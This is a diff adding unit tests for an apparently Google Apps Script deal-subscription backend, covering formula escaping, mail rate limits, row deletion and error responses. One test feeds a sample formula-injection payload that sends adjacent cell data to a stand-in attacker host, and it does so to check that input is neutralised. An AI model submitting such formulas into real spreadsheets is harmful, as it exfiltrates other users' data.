@@ -310,3 +310,43 @@ test('網站與信件呼叫後台都不用名為 c 的參數（Apps Script 會�
   const sub = fs.readFileSync(__dirname + '/../gas/Subscribe.gs', 'utf8');
   assert.ok(!sub.includes("'&c='"));
 });
+
+test('試算表公式注入：名稱、email 開頭是 = + - @ 會加單引號（網友登錄也一樣）', () => {
+  const env = makeEnv({deals: {}, status: OK_STATUS});
+  post(env, 'c@x.com', '555', '=IMPORTXML("https://evil.example/?"&A2,"//a")');
+  assert.strictEqual(env.sheets.subs.rows.find(r => r[0] === 'c@x.com')[2], `'=IMPORTXML("https://evil.example/?"&A2,"//a")`);
+  post(env, 'd@x.com', '556', '一般名稱');
+  assert.strictEqual(env.sheets.subs.rows.find(r => r[0] === 'd@x.com')[2], '一般名稱');
+});
+
+test('確認信每日上限：陌生信箱一天最多 30 封，超過回傳 mail_limit；已確認的信箱不受影響', () => {
+  const env = makeEnv({deals: {}, status: OK_STATUS});
+  post(env, 'ok@x.com', '111');
+  const tok = env.sheets.emails.rows.find(r => r[0] === 'ok@x.com')[1];
+  env.ctx.doGet({parameter: {a: 'confirm', t: tok}});
+  const results = [];
+  for (let i = 0; i < 40; i++) results.push(post(env, `bot${i}@x.com`, '555'));
+  assert.strictEqual(env.mails.length, 30);
+  assert.deepStrictEqual(results[39], {ok: false, error: 'mail_limit'});
+  assert.ok(!env.sheets.emails.rows.some(r => r[0] === 'bot39@x.com'));   // 沒寄信就不留資料
+  assert.deepStrictEqual(post(env, 'ok@x.com', '222'), {ok: true, status: 'active', added: true, mailed: false});
+});
+
+test('每日寄信途中有人停止追蹤（刪列）：已通知紀錄寫回正確的那一列', () => {
+  const env = makeEnv({deals: {}, status: OK_STATUS});
+  ['a', 'b', 'c'].forEach((n, i) => post(env, `${n}@x.com`, String(111 * (i + 1))));
+  env.sheets.emails.rows.forEach((r, i) => { if (i) r[2] = true; });
+  env.sheets.subs.rows.forEach((r, i) => { if (i) r[3] = 'active'; });
+  env.setDeals({'111': [D({c: '111'})], '222': [D({c: '222', p: 500})], '333': [D({c: '333', p: 300})]});
+  const send = env.ctx.MailApp.sendEmail; let first = true;
+  env.ctx.MailApp.sendEmail = m => { if (first) { first = false; env.sheets.subs.rows.splice(1, 1); } return send(m); };
+  env.ctx.sendNotifications_();
+  const rows = env.sheets.subs.rows.slice(1);
+  assert.deepStrictEqual(rows.map(r => [r[0], r[5]]), [['b@x.com', 's:500:2026-12-20'], ['c@x.com', 's:300:2026-12-20']]);
+});
+
+test('後台出錯時回傳 JSON 錯誤（網頁才看得到原因）', () => {
+  const env = makeEnv({deals: {}, status: OK_STATUS});
+  env.ctx.subsSheet_ = () => { throw new Error('試算表壞了'); };
+  assert.deepStrictEqual(post(env, 'z@x.com', '555'), {ok: false, error: 'server'});
+});
